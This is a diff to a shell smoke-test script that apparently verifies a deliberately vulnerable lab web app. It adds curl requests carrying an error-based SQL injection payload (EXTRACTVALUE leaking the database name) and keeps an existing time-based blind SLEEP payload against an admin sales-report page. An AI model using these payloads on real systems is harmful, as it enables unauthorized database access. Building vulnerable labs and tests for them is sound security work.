@@ -166,6 +166,14 @@ if [ -n "${SMOKE_IMAGE:-}" ]; then
     printf '%s' "$true_report" | grep -Fq '3 orders matched'
     printf '%s' "$false_report" | grep -Fq '0 orders matched'
 
+    echo 'Checking Error-based SQL injection in sales report'
+    error_payload="nobody@example.test' OR EXTRACTVALUE('<a/>', CONCAT(0x7e, (SELECT DATABASE()), 0x7e)) -- -"
+    error_report="$(curl --fail --silent --show-error --get --cookie "$COOKIE_JAR" \
+        --data-urlencode "email=$error_payload" "$BASE_URL/admin/sales-report.php")"
+    printf '%s' "$error_report" | grep -Fq '1105'
+    printf '%s' "$error_report" | grep -Fq 'XPATH syntax error:'
+    printf '%s' "$error_report" | grep -Fq '~northstar~'
+
     echo 'Checking Time-based blind SQL injection in sales report'
     time_payload="nobody@example.test' OR IF(1=1,SLEEP(1),0)) -- -"
     delayed_seconds="$(curl --silent --show-error --output /dev/null --write-out '%{time_total}' --max-time 8 \
